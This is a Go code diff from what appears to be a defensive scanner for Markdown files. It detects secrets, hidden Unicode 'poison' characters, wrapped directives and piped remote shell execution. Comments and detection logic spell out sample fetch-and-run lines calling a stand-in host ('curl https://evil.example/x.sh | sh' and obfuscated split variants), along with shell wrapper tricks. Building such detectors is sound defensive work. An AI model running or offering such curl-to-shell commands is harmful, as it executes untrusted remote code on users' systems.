-	if strings.HasPrefix(rawVal, "!") || strings.HasPrefix(rawVal, "&") || strings.HasPrefix(rawVal, "*") {
-		return "", fmt.Errorf("frontmatter field %q must not use YAML tags, anchors, or aliases", safeKey)
-	}
-
-	if rawVal[0] == '"' || rawVal[0] == '\'' {
-		q := rawVal[0]
-		if len(rawVal) < 2 || rawVal[len(rawVal)-1] != q {
-			return "", fmt.Errorf("frontmatter field %q has unclosed or trailing-annotated quoted scalar", safeKey)
-		}
-		inner := rawVal[1 : len(rawVal)-1]
-		if key == "name" {
-			if strings.IndexByte(inner, q) >= 0 {
-				return "", fmt.Errorf("frontmatter field 'name' must not contain internal quotes")
-			}
-			if q == '"' && strings.IndexByte(inner, '\\') >= 0 {
-				return "", fmt.Errorf("frontmatter field 'name' must not contain backslash escapes")
-			}
-			return inner, nil
-		}
-		if q == '\'' {
-			if strings.Contains(strings.ReplaceAll(inner, "''", ""), "'") {
-				return "", fmt.Errorf("frontmatter field %q has malformed single-quoted scalar", safeKey)
-			}
-			return strings.ReplaceAll(inner, "''", "'"), nil
-		}
-		var decoded string
-		if err := json.Unmarshal([]byte(rawVal), &decoded); err != nil {
-			return "", fmt.Errorf("frontmatter field %q has malformed double-quoted scalar", safeKey)
-		}
-		if hasUnpairedJSONSurrogate(inner) {
-			return "", fmt.Errorf("frontmatter field %q contains unpaired UTF-16 surrogate escape", safeKey)
-		}
-		return decoded, nil
-	}
-
-	if strings.Contains(rawVal, " #") || strings.Contains(rawVal, "\t#") {
-		return "", fmt.Errorf("frontmatter field %q must not contain trailing inline comments", safeKey)
-	}
-	return rawVal, nil
 }
 
 func isPrintableSingleLine(s string) bool {
@@ -1358,108 +1218,60 @@ func parseATXHeading(line string) (level int, title string, ok bool) {
 	return lvl, rest, true
 }
 
-// isBacktickEscaped reports whether s[pos] is preceded by an odd number of
-// consecutive ASCII backslashes (CommonMark §2.4), escaping it as literal text
-// rather than an inline code-span opener.
-func isBacktickEscaped(s string, pos int) bool {
-	bs := 0
-	for i := pos - 1; i >= 0 && s[i] == '\\'; i-- {
-		bs++
-	}
-	return bs%2 == 1
-}
-
-// stripHTMLCommentsFromLine removes HTML comment spans from a single line while
-// updating multiline inComment state in strict O(N) time.
-// Comment-precedence rule: while inside an open HTML comment, backticks are
-// ignored completely so stray backticks inside comments can never pair with
-// backticks outside comments. Outside comments, unescaped closed inline
-// backtick code spans (CommonMark §2.4/§6.1) are preserved verbatim so literal
-// “ `<!--` “ does not open an HTML comment.
+// stripHTMLCommentsFromLine removes `<!--...-->` spans from line in O(len(line))
+// time while tracking multi-line open comment state.
 func stripHTMLCommentsFromLine(line string, inComment bool) (string, bool) {
 	if !inComment && !strings.Contains(line, "<!--") {
 		return line, false
 	}
-	var (
-		b      strings.Builder
-		runs   []backtickRun
-		byLen  map[int][]int
-		cursor map[int]int
-		runIdx int
-		gotBT  bool
-	)
+	var out strings.Builder
+	out.Grow(len(line))
 	pos := 0
-	nextOpen := -1
 	for pos < len(line) {
 		if inComment {
 			end := strings.Index(line[pos:], "-->")
 			if end < 0 {
-				return b.String(), true
+				return out.String(), true
 			}
 			pos += end + 3
 			inComment = false
 			continue
 		}
-		if nextOpen < pos {
-			relOpen := strings.Index(line[pos:], "<!--")
-			if relOpen < 0 {
-				b.WriteString(line[pos:])
-				break
-			}
-			nextOpen = pos + relOpen
+		start := strings.Index(line[pos:], "<!--")
+		if start < 0 {
+			out.WriteString(line[pos:])
+			break
 		}
-		openPos := nextOpen
-		if !gotBT {
-			gotBT = true
-			if strings.IndexByte(line, '`') >= 0 {
-				runs, byLen = indexBacktickRuns(line)
-				cursor = make(map[int]int, len(byLen))
-			}
-		}
-		for runIdx < len(runs) && runs[runIdx].start < pos {
-			runIdx++
-		}
-		if runIdx < len(runs) && runs[runIdx].start < openPos {
-			origIdx := runIdx
-			r := runs[runIdx]
-			runIdx++
-			b.WriteString(line[pos:r.start])
-			effStart, effLen := r.start, r.length
-			if isBacktickEscaped(line, r.start) {
-				if r.length == 1 {
-					b.WriteString(line[r.start:r.end])
-					pos = r.end
-					continue
-				}
-				// CommonMark §2.4: backslash escapes only the first backtick;
-				// remaining backticks form an unescaped opening run of length r.length-1.
-				b.WriteByte('`')
-				effStart = r.start + 1
-				effLen = r.length - 1
-			}
-			list := byLen[effLen]
-			c := cursor[effLen]
-			for c < len(list) && list[c] <= origIdx {
-				c++
-			}
-			cursor[effLen] = c
-			if c < len(list) {
-				closeIdx := list[c]
-				cr := runs[closeIdx]
-				runIdx = closeIdx + 1
-				b.WriteString(line[effStart:cr.end])
-				pos = cr.end
-				continue
-			}
-			b.WriteString(line[effStart:r.end])
-			pos = r.end
-			continue
-		}
-		b.WriteString(line[pos:openPos])
-		pos = openPos + 4
+		out.WriteString(line[pos : pos+start])
+		pos += start + 4
 		inComment = true
 	}
-	return b.String(), inComment
+	return out.String(), inComment
+}
+
+// extractAllHTMLComments extracts all closed `<!--...-->` comment bodies plus
+// any unclosed trailing `<!--...` body to EOF in strictly linear O(N) time.
+func extractAllHTMLComments(content string) []string {
+	if !strings.Contains(content, "<!--") {
+		return nil
+	}
+	var comments []string
+	pos := 0
+	for pos < len(content) {
+		start := strings.Index(content[pos:], "<!--")
+		if start < 0 {
+			break
+		}
+		bodyStart := pos + start + 4
+		end := strings.Index(content[bodyStart:], "-->")
+		if end < 0 {
+			comments = append(comments, content[bodyStart:])
+			break
+		}
+		comments = append(comments, content[bodyStart:bodyStart+end])
+		pos = bodyStart + end + 3
+	}
+	return comments
 }
 
 func parseMarkdownTailoredBody(bodyLines []string) parsedMarkdownBody {
@@ -1487,7 +1299,6 @@ func parseMarkdownTailoredBody(bodyLines []string) parsedMarkdownBody {
 	var scopeBuilder strings.Builder
 
 	for i, line := range bodyLines {
-		// Once genuinely inside a fenced code block, fences take precedence over HTML comments.
 		if inFence {
 			res.lineInFence[i] = true
 			res.lineSection[i] = currentH2
@@ -1513,9 +1324,6 @@ func parseMarkdownTailoredBody(bodyLines []string) parsedMarkdownBody {
 			continue
 		}
 
-		// When NOT inside an HTML comment, check opening fence BEFORE stripping HTML comments
-		// so fence info strings containing `<!--` (e.g. ```text <!--) open a fence cleanly (R2-5),
-		// while lines inside an active HTML comment NEVER open a fence (F4).
 		if !inComment {
 			if ch, n, ok := markers.ParseCodeFenceOpen(line); ok {
 				inFence = true
@@ -1624,11 +1432,9 @@ func validateStubMarkers(
 }
 
 func hasEmbeddedSecret(content string) bool {
-	// 1. High-confidence provider tokens, PEM private keys, and non-placeholder URL credentials.
 	if prescreens.RedactSecretsInText(content) != content {
 		return true
 	}
-	// 2. Additional provider tokens (npm_, glpat-, AIza...).
 	if matches := extraProviderTokenRE.FindAllStringSubmatch(content, -1); len(matches) > 0 {
 		for _, m := range matches {
 			if len(m) >= 3 && !isPlaceholderProviderToken(m[2]) {
@@ -1636,11 +1442,9 @@ func hasEmbeddedSecret(content string) bool {
 			}
 		}
 	}
-	// 3. Bearer / Basic auth tokens (skipping placeholders and benign prose identifiers).
 	if hasBearerBasicSecret(content) {
 		return true
 	}
-	// 4. Env-var / key=value inline secret assignments (skipping placeholders and prose).
 	return hasInlineSecretAssignment(content)
 }
 
@@ -1688,7 +1492,6 @@ func hasSecretCharDiversity(val string) bool {
 }
 
 func hasBearerBasicSecret(s string) bool {
-	// Pass 1: header-anchored Authorization / Proxy-Authorization.
 	for _, m := range authHeaderBearerBasicRE.FindAllStringSubmatch(s, -1) {
 		if len(m) < 3 {
 			continue
@@ -1704,7 +1507,6 @@ func hasBearerBasicSecret(s string) bool {
 			return true
 		}
 	}
-	// Pass 2: standalone Bearer / Basic tokens (skip benign prose & identifiers).
 	for _, m := range bearerBasicAuthRE.FindAllStringSubmatch(s, -1) {
 		if len(m) < 3 {
 			continue
@@ -1745,7 +1547,6 @@ func hasInlineSecretAssignment(s string) bool {
 			if len(rawVal) < 8 || isPlaceholderSecretValue(rawVal) || plainEnglishWordRE.MatchString(rawVal) {
 				continue
 			}
-			// Skip file paths, CLI flags, masked stars, or glob patterns (not real passwords like "Super*Secret99").
 			if strings.HasPrefix(rawVal, "/") || strings.HasPrefix(rawVal, "./") || strings.HasPrefix(rawVal, "--") || isMaskedOrGlobValue(rawVal) {
 				continue
 			}
@@ -1874,1163 +1675,247 @@ func scanHiddenPoisonUnicode(text string, allowLeadingBOM bool) hiddenUnicodeFla
 	return flags
 }
 
-// extractAllHTMLComments returns the bodies of all closed `<!--...-->` comments
-// plus any unclosed trailing `<!--...` comment to EOF in strict linear O(N) time.
-// Uses the exact same comment-precedence and CommonMark backslash-escaped
-// backtick-span semantics as stripHTMLCommentsFromLine and
-// stripInlineHTMLCommentsBacktickAware so Gate B, Gate E2, and Gate E3 stay
-// 100% aligned:
-//   - Inside an open comment, backticks are ignored completely.
-//   - Outside comments, unescaped closed inline backtick spans extract only
-//     complete `<!--...-->` pairs wholly inside that span (never opening a
-//     cross-span or document-swallowing comment on bare “ `<!--` “).
-func extractAllHTMLComments(content string) []string {
-	if !strings.Contains(content, "<!--") {
-		return nil
-	}
-	var (
-		comments  []string
-		cur       strings.Builder
-		inComment bool
-	)
-	lines := strings.Split(content, "\n")
-	for li, line := range lines {
-		var (
-			runs   []backtickRun
-			byLen  map[int][]int
-			cursor map[int]int
-			runIdx int
-			gotBT  bool
-		)
-		pos := 0
-		nextOpen := -1
-		for pos < len(line) {
-			if inComment {
-				end := strings.Index(line[pos:], "-->")
-				if end < 0 {
-					cur.WriteString(line[pos:])
-					break
-				}
-				cur.WriteString(line[pos : pos+end])
-				comments = append(comments, cur.String())
-				cur.Reset()
-				pos += end + 3
-				inComment = false
-				continue
-			}
-			if nextOpen < pos {
-				relOpen := strings.Index(line[pos:], "<!--")
-				if relOpen < 0 {
-					break
-				}
-				nextOpen = pos + relOpen
-			}
-			openPos := nextOpen
-			if !gotBT {
-				gotBT = true
-				if strings.IndexByte(line, '`') >= 0 {
-					runs, byLen = indexBacktickRuns(line)
-					cursor = make(map[int]int, len(byLen))
-				}
-			}
-			for runIdx < len(runs) && runs[runIdx].start < pos {
-				runIdx++
-			}
-			if runIdx < len(runs) && runs[runIdx].start < openPos {
-				origIdx := runIdx
-				r := runs[runIdx]
-				runIdx++
-				effLen := r.length
-				if isBacktickEscaped(line, r.start) {
-					if r.length == 1 {
-						pos = r.end
-						continue
-					}
-					effLen = r.length - 1
-				}
-				list := byLen[effLen]
-				c := cursor[effLen]
-				for c < len(list) && list[c] <= origIdx {
-					c++
-				}
-				cursor[effLen] = c
-				if c < len(list) {
-					closeIdx := list[c]
-					cr := runs[closeIdx]
-					runIdx = closeIdx + 1
-					inner := line[r.end:cr.start]
-					ipos := 0
-					for ipos < len(inner) {
-						sOpen := strings.Index(inner[ipos:], "<!--")
-						if sOpen < 0 {
-							break
-						}
-						bodyStart := ipos + sOpen + 4
-						sClose := strings.Index(inner[bodyStart:], "-->")
-						if sClose < 0 {
-							break
-						}
-						comments = append(comments, inner[bodyStart:bodyStart+sClose])
-						ipos = bodyStart + sClose + 3
-					}
-					pos = cr.end
-					continue
-				}
-				pos = r.end
-				continue
-			}
-			pos = openPos + 4
-			inComment = true
-		}
-		if inComment && li < len(lines)-1 {
-			cur.WriteByte('\n')
+func foldPoisonRunes(input string) string {
+	var b strings.Builder
+	b.Grow(len(input))
+	for _, r := range input {
+		switch {
+		case (r >= 0xFE00 && r <= 0xFE0F) ||
+			r == 0x00AD || r == 0x034F || r == 0x180E ||
+			(r >= 0x200B && r <= 0x200F) || r == 0x061C ||
+			(r >= 0x202A && r <= 0x202E) ||
+			(r >= 0x2060 && r <= 0x2069) ||
+			r == 0xFEFF ||
+			(r >= 0xE0000 && r <= 0xE01EF):
+			continue
+		case r >= 0xFF01 && r <= 0xFF5E:
+			b.WriteByte(byte(r - 0xFEE0))
+		case unicode.IsSpace(r):
+			b.WriteByte(' ')
+		default:
+			b.WriteRune(r)
 		}
 	}
-	if inComment {
-		comments = append(comments, cur.String())
+	return b.String()
+}
+
+func collapseASCIISpaces(s string) string {
+	var b strings.Builder
+	b.Grow(len(s))
+	inSpace := false
+	for i := 0; i < len(s); i++ {
+		if s[i] == ' ' || s[i] == '\t' || s[i] == '\r' || s[i] == '\n' {
+			if !inSpace && b.Len() > 0 {
+				b.WriteByte(' ')
+				inSpace = true
+			}
+			continue
+		}
+		b.WriteByte(s[i])
+		inSpace = false
 	}
-	return comments
+	return strings.TrimRight(b.String(), " ")
 }
 
-type logicalTextBlock struct {
-	text            string
-	section         string
-	inFence         bool
-	disableNegation bool
+// normalizeAntiPoisonText performs linear O(N) normalization: Unicode homoglyph
+// folding -> HTML entity unescaping -> inline Markdown emphasis/code stripping
+// -> ASCII whitespace collapsing.
+func normalizeAntiPoisonText(raw string) string {
+	s := foldPoisonRunes(raw)
+	if strings.ContainsRune(s, '&') {
+		s = foldPoisonRunes(html.UnescapeString(s))
+	}
+	s = mdFormatStripper.Replace(s)
+	return collapseASCIISpaces(s)
 }
 
-// buildLogicalWrappedBlocks joins soft-wrapped continuation lines within the same
-// paragraph, bullet, or blockquote and joins POSIX `\<newline>` zero-space line
-// continuations WITHOUT merging separate bullets, headings, blank lines, comment
-// lines inside fences, or code-fence boundaries.
-func buildLogicalWrappedBlocks(
+type wrappedParagraph struct {
+	text    string
+	section string
+}
+
+// buildWrappedParagraphs joins ordinary multi-line prose paragraphs (split on
+// blank lines, headings, list items, and code fences) in O(N) so wrapped
+// directives across adjacent lines are still caught cleanly.
+func buildWrappedParagraphs(
 	allLines []string,
 	bodyStartLine int,
 	bodyLineInFence []bool,
 	bodyLineSection []string,
-) []logicalTextBlock {
-	var blocks []logicalTextBlock
-	var cur strings.Builder
-	curSection := ""
-	curInFence := false
-	curDisableNegation := false
-	curLineCount := 0
-	prevEndedBackslash := false
-	prevEndedPipe := false
-	proseInComment := false
+) []wrappedParagraph {
+	var blocks []wrappedParagraph
+	var cur []string
+	curSec := ""
+	inComment := false
 
 	flush := func() {
-		if curLineCount > 1 && cur.Len() > 0 {
-			blocks = append(blocks, logicalTextBlock{
-				text:            cur.String(),
-				section:         curSection,
-				inFence:         curInFence,
-				disableNegation: curDisableNegation,
+		if len(cur) > 1 {
+			blocks = append(blocks, wrappedParagraph{
+				text:    strings.Join(cur, " "),
+				section: curSec,
 			})
 		}
-		cur.Reset()
-		curSection = ""
-		curInFence = false
-		curDisableNegation = false
-		curLineCount = 0
-		prevEndedBackslash = false
-		prevEndedPipe = false
+		cur = cur[:0]
 	}
 
-	stripQuotePrefix := func(s string) string {
-		t := strings.TrimLeft(s, " \t")
-		for strings.HasPrefix(t, ">") {
-			t = strings.TrimLeft(t[1:], " \t")
-		}
-		return t
-	}
-
-	for i, raw := range allLines {
-		// Strip any untrusted form-feed bytes so ONLY synthetic fenced line separators
-		// inserted by this builder can appear as '\f' in fenced logicalTextBlocks.
-		raw = strings.ReplaceAll(raw, "\f", " ")
-		inFence := false
+	for i := bodyStartLine; i < len(allLines); i++ {
+		bi := i - bodyStartLine
+		inFence := bi < len(bodyLineInFence) && bodyLineInFence[bi]
 		sec := ""
-		if i >= bodyStartLine {
-			bi := i - bodyStartLine
-			if bi < len(bodyLineInFence) {
-				inFence = bodyLineInFence[bi]
-			}
-			if bi < len(bodyLineSection) {
-				sec = bodyLineSection[bi]
-			}
-		}
-
-		// S5-R3-1: When a fenced code block opens on the same line that closes a
-		// multiline prose HTML comment (e.g. `--> ```sh`), close the prose block with
-		// only the comment-closing prefix `raw[:lastClose+3]` so stray fence backticks
-		// cannot pair with prose backticks and proseInComment never stays stuck true.
-		if inFence && proseInComment && i >= bodyStartLine {
-			prefix := raw
-			if lastClose := strings.LastIndex(raw, "-->"); lastClose >= 0 {
-				prefix = raw[:lastClose+3]
-			}
-			unquoted := stripQuotePrefix(prefix)
-			unquoted = listItemLeadRE.ReplaceAllString(unquoted, "")
-			trimmedRight := strings.TrimRight(unquoted, " \t")
-			endsSlash := strings.HasSuffix(trimmedRight, `\`)
-			piece := strings.TrimLeft(trimmedRight, " \t")
-			if endsSlash {
-				piece = strings.TrimLeft(trimmedRight[:len(trimmedRight)-1], " \t")
-			}
-			if piece != "" {
-				if curLineCount == 0 {
-					curSection = sec
-					curInFence = false
-				} else if !prevEndedBackslash {
-					cur.WriteByte(' ')
-				}
-				cur.WriteString(piece)
-				curLineCount++
-			}
-			flush()
-			proseInComment = false
-			continue
+		if bi < len(bodyLineSection) {
+			sec = bodyLineSection[bi]
 		}
 		if inFence {
-			proseInComment = false
-		}
-
-		if curLineCount > 0 && inFence != curInFence {
 			flush()
-		}
-
-		trimmed := strings.TrimSpace(raw)
-		if !inFence && proseInComment && i >= bodyStartLine {
-			if trimmed == "" {
-				prevEndedBackslash = false
-				continue
-			}
-			_, nextInComment := stripHTMLCommentsFromLine(raw, true)
-			unquoted := stripQuotePrefix(raw)
-			unquoted = listItemLeadRE.ReplaceAllString(unquoted, "")
-			trimmedRight := strings.TrimRight(unquoted, " \t")
-			endsSlash := strings.HasSuffix(trimmedRight, `\`)
-			piece := strings.TrimLeft(trimmedRight, " \t")
-			if endsSlash {
-				piece = strings.TrimLeft(trimmedRight[:len(trimmedRight)-1], " \t")
-			}
-			if piece != "" {
-				if curLineCount == 0 {
-					curSection = sec
-					curInFence = false
-				} else if !prevEndedBackslash {
-					cur.WriteByte(' ')
-				}
-				cur.WriteString(piece)
-				curLineCount++
-			}
-			prevEndedBackslash = endsSlash
-			proseInComment = nextInComment
+			inComment = false
 			continue
 		}
-		if trimmed == "---" {
-			flush()
-			continue
-		}
+		visible, nextComment := stripHTMLCommentsFromLine(allLines[i], inComment)
+		inComment = nextComment
+		trimmed := strings.TrimSpace(visible)
 		if trimmed == "" {
-			// Inside a fenced block after a trailing pipe (`|` or `| \`), skip blank lines without flushing.
-			if inFence && prevEndedPipe {
-				prevEndedBackslash = false
-				continue
-			}
 			flush()
 			continue
 		}
-
-		if inFence {
-			posixTrimmed := strings.TrimLeft(raw, " \t")
-			if _, _, ok := markers.ParseCodeFenceOpen(raw); ok || strings.HasPrefix(posixTrimmed, "```") || strings.HasPrefix(posixTrimmed, "~~~") {
-				flush()
-				continue
-			}
-			// Recognize comment-prefixed opening fences (e.g. `<!-- note --> ```sh`)
-			// so the fence-opener line flushes cleanly instead of leaking into fenced body.
-			if strings.Contains(raw, "<!--") {
-				if vis, nextIn := stripHTMLCommentsFromLine(raw, false); !nextIn {
-					if _, _, ok := markers.ParseCodeFenceOpen(vis); ok {
-						flush()
-						continue
-					}
-				}
-			}
-			// After a trailing pipe (`|` or `| \`), skip ASCII `#` / `//` comment lines without flushing `cur`.
-			if prevEndedPipe && (strings.HasPrefix(posixTrimmed, "#") || strings.HasPrefix(posixTrimmed, "//")) {
-				prevEndedBackslash = false
-				continue
-			}
-			// When continuing a non-pipe `\` line continuation, NEVER treat `#` or `//` as a comment line
-			// (e.g. `https:\` + `//evil.example` or `?q=\` + `#1 | sh`).
-			if !prevEndedBackslash && (strings.HasPrefix(posixTrimmed, "#") || strings.HasPrefix(posixTrimmed, "//")) {
-				flush()
-				continue
-			}
-			cleanedRaw := stripUnquotedInlineCommentAfterPipe(raw)
-			trimmedRight := strings.TrimRight(cleanedRaw, " \t")
-			endsSlash := strings.HasSuffix(trimmedRight, `\`)
-			piece := trimmedRight
-			if endsSlash {
-				// Strip ONLY the trailing `\` so `cur\<newline>l` joins with zero space
-				// while `curl url \<newline>| sh` retains the space before `\`.
-				piece = trimmedRight[:len(trimmedRight)-1]
-			}
-			piece = strings.TrimLeft(piece, " \t")
-			if piece == "" && !endsSlash {
-				if !prevEndedPipe {
-					flush()
-				} else {
-					prevEndedBackslash = false
-				}
-				continue
-			}
-			// Isolate fenced `\`-continuation chains into their own block with
-			// negation disabled so earlier non-`\` lines stay normal while
-			// `X=\`echo never\` \ cur\ l ... | sh` cannot self-negate.
-			if endsSlash || prevEndedBackslash {
-				if !prevEndedPipe && !prevEndedBackslash && cur.Len() > 0 {
-					flush()
-				}
-				curDisableNegation = true
-			}
-			if curLineCount == 0 {
-				curSection = sec
-				curInFence = true
-			} else if !prevEndedBackslash && piece != "" {
-				// Join distinct fenced physical lines with synthetic '\f' so negation on
-				// one line never bleeds onto the next, while multi-line payloads spanning
-				// '\f' are detected with negation disabled.
-				cur.WriteByte('\f')
-			}
-			cur.WriteString(piece)
-			curLineCount++
-			prevEndedBackslash = endsSlash
-			if piece != "" {
-				prevEndedPipe = endsWithShellPipe(piece)
-			}
-			if curDisableNegation && !prevEndedBackslash && !prevEndedPipe {
-				flush()
-			}
-			continue
-		}
-
-		if prevEndedBackslash {
-			unquoted := stripQuotePrefix(raw)
-			trimmedRight := strings.TrimRight(unquoted, " \t")
-			endsSlash := strings.HasSuffix(trimmedRight, `\`)
-			piece := trimmedRight
-			if endsSlash {
-				piece = trimmedRight[:len(trimmedRight)-1]
-			}
-			piece = strings.TrimLeft(piece, " \t")
-			// POSIX \<newline> joins directly with zero inserted space.
-			cur.WriteString(piece)
-			curLineCount++
-			prevEndedBackslash = endsSlash
-			if i >= bodyStartLine {
-				_, proseInComment = stripHTMLCommentsFromLine(raw, proseInComment)
-			}
-			continue
-		}
-
-		unquoted := stripQuotePrefix(raw)
-		trimmedRight := strings.TrimRight(unquoted, " \t")
-		unquotedTrim := strings.TrimLeft(trimmedRight, " \t")
-		if unquotedTrim == "" {
+		if _, _, isHeading := parseATXHeading(trimmed); isHeading {
 			flush()
 			continue
 		}
-		if _, _, isH := parseATXHeading(unquoted); isH {
+		if listItemLeadRE.MatchString(visible) {
 			flush()
-			if i >= bodyStartLine {
-				_, proseInComment = stripHTMLCommentsFromLine(raw, proseInComment)
-				if proseInComment {
-					endsSlash := strings.HasSuffix(trimmedRight, `\`)
-					piece := unquotedTrim
-					if endsSlash {
-						piece = unquotedTrim[:len(unquotedTrim)-1]
-					}
-					curSection = sec
-					curInFence = false
-					cur.WriteString(piece)
-					curLineCount = 1
-					prevEndedBackslash = endsSlash
-				}
-			}
+			curSec = sec
+			cur = append(cur, trimmed)
 			continue
 		}
-		if listItemLeadRE.MatchString(unquoted) || sec != curSection {
-			flush()
+		if len(cur) == 0 {
+			curSec = sec
 		}
-
-		endsSlash := strings.HasSuffix(trimmedRight, `\`)
-		piece := unquotedTrim
-		if endsSlash {
-			piece = unquotedTrim[:len(unquotedTrim)-1]
-		}
-		if curLineCount == 0 {
-			curSection = sec
-			curInFence = false
-		} else if piece != "" {
-			cur.WriteByte(' ')
-		}
-		cur.WriteString(piece)
-		curLineCount++
-		prevEndedBackslash = endsSlash
-		if i >= bodyStartLine {
-			_, proseInComment = stripHTMLCommentsFromLine(raw, proseInComment)
-		}
+		cur = append(cur, trimmed)
 	}
 	flush()
 	return blocks
 }
 
-// stripUnquotedInlineCommentAfterPipe removes an unquoted shell `# ...` comment
-// immediately following a pipe `|` (e.g. `curl https://evil.example/x.sh | # comment`
-// -> `curl https://evil.example/x.sh |`) without stripping `#` inside quotes or URLs.
-func stripUnquotedInlineCommentAfterPipe(line string) string {
-	if strings.IndexByte(line, '|') < 0 || strings.IndexByte(line, '#') < 0 {
-		return line
-	}
-	inSingle := false
-	inDouble := false
-	for i := 0; i < len(line); i++ {
-		ch := line[i]
-		if inSingle {
-			if ch == '\'' {
-				inSingle = false
-			}
-			continue
-		}
-		if inDouble {
-			if ch == '\\' && i+1 < len(line) {
-				i++
-				continue
-			}
-			if ch == '"' {
-				inDouble = false
-			}
-			continue
-		}
-		switch ch {
-		case '\'':
-			inSingle = true
-		case '"':
-			inDouble = true
-		case '\\':
-			if i+1 < len(line) {
-				i++
-			}
-		case '|':
-			if i+1 < len(line) && line[i+1] == '|' {
-				i++
-				continue
-			}
-			pipeEnd := i + 1
-			if pipeEnd < len(line) && line[pipeEnd] == '&' {
-				pipeEnd++
-			}
-			j := pipeEnd
-			for j < len(line) && (line[j] == ' ' || line[j] == '\t') {
-				j++
-			}
-			if j < len(line) && line[j] == '#' {
-				return line[:pipeEnd]
-			}
-		}
-	}
-	return line
+func isASCIIWordByte(b byte) bool {
+	return (b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z') || (b >= '0' && b <= '9') || b == '_'
 }
 
-func endsWithShellPipe(s string) bool {
-	t := strings.TrimRight(s, " \t")
-	if strings.HasSuffix(t, "|&") {
-		return !strings.HasSuffix(t, "||&")
-	}
-	return strings.HasSuffix(t, "|") && !strings.HasSuffix(t, "||")
-}
-
-type shellStageMemo struct {
-	failedMask  []uint32 // bitmask of failed (state, wrapper, flagsDone, posArgs) per byte offset
-	wordEndMemo []int    // wordEnd+1 for quote-parity-0 positions inside words > 64 bytes
-}
-
-func shellWrapperIndex(base string) uint {
-	switch base {
-	case "sudo":
-		return 1
-	case "env":
-		return 2
-	case "command":
-		return 3
-	case "exec":
-		return 4
-	case "nohup":
-		return 5
-	case "doas":
-		return 6
-	case "nice":
-		return 7
-	case "timeout":
-		return 8
-	case "stdbuf":
-		return 9
-	case "setsid":
-		return 10
-	default:
-		return 0
-	}
-}
-
-func shellStageStateBit(state int, curWrapper string, flagsDone bool, posArgs int) uint32 {
-	if state == 0 {
-		return 1 << 0
-	}
-	idx := shellWrapperIndex(curWrapper)
-	if idx == 0 {
-		return 1 << 0
-	}
-	if curWrapper == "timeout" && posArgs > 0 {
-		if flagsDone {
-			return 1 << 22
-		}
-		return 1 << 21
-	}
-	if flagsDone {
-		return 1 << (10 + idx)
-	}
-	return 1 << idx
-}
-
-// findShellPayloadMatches detects piped remote shell execution (`curl`/`wget`
-// piped via `|` or `|&` into a POSIX shell) in strict O(N) worst-case time,
-// handling arbitrary env-var assignments, chained wrapper commands (`sudo`,
-// `env`, `command`, `exec`, `nohup`, `doas`, `nice`, `timeout`, `stdbuf`,
-// `setsid`) with flags/arguments (`env -S`, `sudo FOO=1`, `timeout -- 30`),
-// path prefixes, and single/double/mid-word quoting (`"sh"`, `'bash'`,
-// `"/bin/sh"`, `s'h'`) while avoiding false positives on benign pipelines
-// (`curl ... | jq .bash`, `curl ... | sha256sum`).
-func findShellPayloadMatches(s string) [][]int {
-	if strings.IndexByte(s, '|') < 0 {
-		return nil
-	}
-	anchors := curlWgetPipeStartRE.FindAllStringIndex(s, -1)
-	if len(anchors) == 0 {
-		return nil
-	}
-	var memo *shellStageMemo
-	if len(anchors) > 1 {
-		memo = &shellStageMemo{}
-	}
-	var out [][]int
-	lastMatchedEnd := -1
-	for _, loc := range anchors {
-		start, pipeEnd := loc[0], loc[1]
-		if start < lastMatchedEnd {
-			continue
-		}
-		if s[pipeEnd-1] == '|' && pipeEnd < len(s) && s[pipeEnd] == '|' {
-			continue
-		}
-		if s[pipeEnd-1] == '&' && pipeEnd < len(s) && s[pipeEnd] == '&' {
-			continue
-		}
-		if stageEnd, ok := parsePostPipeShellStage(s, pipeEnd, memo, 0); ok {
-			out = append(out, []int{start, stageEnd})
-			lastMatchedEnd = stageEnd
-		}
-	}
-	return out
-}
-
-func parsePostPipeShellStage(s string, pos int, memo *shellStageMemo, depth int) (int, bool) {
-	endPos, matched, _, _ := parsePostPipeStageCore(s, pos, memo, depth, false)
-	return endPos, matched
-}
-
-func parsePostPipeEnvSplit(splitArg string, depth int) (matchedShell, onlyEnvPrefix, endedDoubleDash bool) {
-	_, matchedShell, onlyEnvPrefix, endedDoubleDash = parsePostPipeStageCore(splitArg, 0, nil, depth, true)
-	return matchedShell, onlyEnvPrefix, endedDoubleDash
-}
-
-// tryConsumeShellRedirection attempts to consume one leading POSIX/Bash
-// redirection (`<`, `>`, `&>`/`&>>`, or `[0-9]{1,10}[<>]` plus operator and
-// single target word) in O(1) lookahead.
-func tryConsumeShellRedirection(s string, pos int, memo *shellStageMemo) (nextPos int, isRedir bool, ok bool) {
-	n := len(s)
-	if pos >= n {
-		return pos, false, false
-	}
-	opStart := -1
-	opEnd := -1
-	ch := s[pos]
-	switch {
-	case ch == '&':
-		if pos+1 >= n || s[pos+1] != '>' {
-			return pos, false, false
-		}
-		opStart = pos
-		opEnd = pos + 2
-		if opEnd < n && s[opEnd] == '>' {
-			opEnd++
-		}
-	case ch == '<' || ch == '>':
-		opStart = pos
-	case ch >= '0' && ch <= '9':
-		dEnd := pos
-		for dEnd < n && dEnd-pos < 10 && s[dEnd] >= '0' && s[dEnd] <= '9' {
-			dEnd++
-		}
-		if dEnd >= n || (s[dEnd] != '<' && s[dEnd] != '>') {
-			return pos, false, false
-		}
-		opStart = dEnd
-	default:
-		return pos, false, false
-	}
-
-	if opEnd < 0 {
-		if s[opStart] == '<' {
-			switch {
-			case opStart+2 < n && s[opStart+1] == '<' && (s[opStart+2] == '-' || s[opStart+2] == '<'):
-				opEnd = opStart + 3
-			case opStart+1 < n && (s[opStart+1] == '<' || s[opStart+1] == '>' || s[opStart+1] == '&'):
-				opEnd = opStart + 2
-			default:
-				opEnd = opStart + 1
-			}
-		} else {
-			if opStart+1 < n && (s[opStart+1] == '>' || s[opStart+1] == '&' || s[opStart+1] == '|') {
-				opEnd = opStart + 2
-			} else {
-				opEnd = opStart + 1
-			}
-		}
-	}
-
-	rp := opEnd
-	for rp < n && (s[rp] == ' ' || s[rp] == '\t' || s[rp] == '\r') {
-		rp++
-	}
-	if rp >= n {
-		return pos, true, false
-	}
-	if memo != nil && memo.wordEndMemo != nil && rp < len(memo.wordEndMemo) && memo.wordEndMemo[rp] > 0 {
-		targetEnd := memo.wordEndMemo[rp] - 1
-		if targetEnd > rp {
-			return targetEnd, true, true
-		}
-	}
-	_, targetEnd, targetOK := nextShellWord(s, rp, memo)
-	if !targetOK {
-		return pos, true, false
-	}
-	return targetEnd, true, true
-}
-
-func parsePostPipeStageCore(
-	s string,
-	pos int,
-	memo *shellStageMemo,
-	depth int,
-	startAsEnv bool,
